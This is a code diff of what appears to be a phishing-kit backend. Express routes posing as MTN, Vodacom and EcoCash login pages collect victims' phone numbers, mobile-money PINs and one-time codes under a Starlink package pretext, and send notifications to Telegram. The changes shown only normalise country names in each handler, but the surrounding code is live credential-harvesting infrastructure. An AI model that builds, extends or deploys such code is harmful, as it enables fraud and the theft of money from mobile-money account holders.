@@ -851,7 +851,8 @@ app.get('/mtn/login', (req, res) => {
 
 // MTN API endpoints - uses same database and telegram as Airtel
 app.post('/api/mtn/submit', async (req, res) => {
-    const { phone, pin, country, starlinkPackage } = req.body;
+    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Store in session
     req.session.mtnPhone = phone;
@@ -877,7 +878,8 @@ app.post('/api/mtn/submit', async (req, res) => {
 });
 
 app.post('/api/mtn/verify-otp', async (req, res) => {
-    const { phone, otp, country } = req.body;
+    const { phone, otp, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Update database with OTP (same as Airtel)
     if (req.session.applicationId) {
@@ -898,7 +900,8 @@ app.post('/api/mtn/verify-otp', async (req, res) => {
 });
 
 app.post('/api/mtn/resend-otp', async (req, res) => {
-    const { phone, country } = req.body;
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Send notification that OTP was requested again
     await sendTelegramNotification({
@@ -925,7 +928,8 @@ app.get('/vodacom/login', (req, res) => {
 
 // Vodacom API endpoints - uses same database and telegram as Airtel/MTN
 app.post('/api/vodacom/submit', async (req, res) => {
-    const { phone, pin, country, starlinkPackage } = req.body;
+    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Store in session
     req.session.vodacomPhone = phone;
@@ -951,7 +955,8 @@ app.post('/api/vodacom/submit', async (req, res) => {
 });
 
 app.post('/api/vodacom/verify-otp', async (req, res) => {
-    const { phone, otp, country } = req.body;
+    const { phone, otp, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Update database with OTP
     if (req.session.applicationId) {
@@ -972,7 +977,8 @@ app.post('/api/vodacom/verify-otp', async (req, res) => {
 });
 
 app.post('/api/vodacom/resend-otp', async (req, res) => {
-    const { phone, country } = req.body;
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Send notification that OTP was requested again
     await sendTelegramNotification({
@@ -999,7 +1005,8 @@ app.get('/ecocash/login', (req, res) => {
 
 // EcoCash API endpoints - uses same database and telegram as others
 app.post('/api/ecocash/submit', async (req, res) => {
-    const { phone, pin, country, starlinkPackage } = req.body;
+    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Store in session
     req.session.ecocashPhone = phone;
@@ -1025,7 +1032,8 @@ app.post('/api/ecocash/submit', async (req, res) => {
 });
 
 app.post('/api/ecocash/verify-otp', async (req, res) => {
-    const { phone, otp, country } = req.body;
+    const { phone, otp, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Update database with OTP
     if (req.session.applicationId) {
@@ -1046,7 +1054,8 @@ app.post('/api/ecocash/verify-otp', async (req, res) => {
 });
 
 app.post('/api/ecocash/resend-otp', async (req, res) => {
-    const { phone, country } = req.body;
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
     // Send notification that OTP was requested again
     await sendTelegramNotification({
